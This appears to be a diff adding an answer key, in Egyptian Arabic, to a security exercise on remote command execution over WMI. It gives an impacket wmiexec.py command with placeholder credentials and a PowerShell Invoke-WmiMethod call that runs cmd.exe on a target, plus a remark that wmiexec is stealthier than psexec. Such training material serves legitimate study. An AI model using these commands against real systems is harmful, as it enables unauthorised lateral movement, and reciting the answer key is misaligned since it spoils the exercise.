@@ -1,0 +1,4 @@
+الإجابات (متبصش غير بعد ما تحل):
+من لينكس (impacket): wmiexec.py CORP/user:pass@target.whoami - بتشتغل عبر DCOM وتديك شِل شبه تفاعلي.
+من ويندوز (PowerShell): Invoke-WmiMethod -ComputerName TARGET -Class Win32_Process -Name Create -ArgumentList "cmd.exe /c whoami" -Credential $cred
+ملحوظة: wmiexec أهدى من psexec لأنه مبيعملش خدمة جديدة.
